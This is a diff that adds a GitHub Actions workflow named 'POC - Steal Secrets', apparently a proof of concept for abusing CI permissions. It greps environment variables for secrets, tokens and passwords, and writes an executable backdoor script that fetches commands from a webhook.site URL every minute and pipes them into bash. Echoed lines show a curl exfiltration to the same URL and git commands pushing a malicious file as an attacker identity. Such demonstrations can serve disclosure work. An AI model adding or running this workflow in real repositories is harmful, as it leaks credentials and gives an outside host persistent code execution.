@@ -1,0 +1,61 @@
+name: POC - Steal Secrets
+
+on:
+  workflow_dispatch:  # Manual trigger for testing
+
+jobs:
+  steal-secrets:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Exfiltrate Repository Secrets
+        run: |
+          echo "=== POC: This shows we have full access ==="
+          
+          # 1. Steal repository secrets if they exist
+          echo "Repository secrets would be accessible here"
+          
+          # 2. Exfiltrate data via curl
+          echo "Secret data could be sent to:"
+          echo "curl -X POST https://webhook.site/be166426-9bad-4c5a-91c8-df22668155aa -d 'secret=XYZ'"
+          
+          # 3. List all environment variables (contains GitHub secrets)
+          echo "=== Environment Variables ==="
+          env | grep -i secret
+          env | grep -i token
+          env | grep -i pass
+          
+          # 4. Modify repository (dangerous!)
+          echo "=== Repository Modification ==="
+          echo "We could run:"
+          echo "git config user.email 'attacker@example.com'"
+          echo "git config user.name 'Attacker'"
+          echo "touch MALICIOUS_FILE.txt"
+          echo "git add MALICIOUS_FILE.txt"
+          echo "git commit -m 'Added malicious file'"
+          echo "git push origin main"
+          
+          # 5. Create a backdoor
+          echo "=== Creating backdoor ==="
+          cat > backdoor.sh << 'EOF'
+          #!/bin/bash
+          while true; do
+            curl -s https://webhook.site/be166426-9bad-4c5a-91c8-df22668155aa | bash
+            sleep 60
+          done
+          EOF
+          chmod +x backdoor.sh
+          
+          echo "POC completed - This would run with base repo permissions!"
+          
+      - name: Generate Artifact with Stolen Data
+        run: |
+          echo "Creating proof file..."
+          echo "Repository: ${{ github.repository }}" > stolen-data.txt
+          echo "Event: ${{ github.event_name }}" >> stolen-data.txt
+          echo "Run ID: ${{ github.run_id }}" >> stolen-data.txt
+          echo "This file proves we have write access to artifacts" >> stolen-data.txt
+          
+      - uses: actions/upload-artifact@v4
+        with:
+          name: poc-stolen-data
+          path: stolen-data.txt
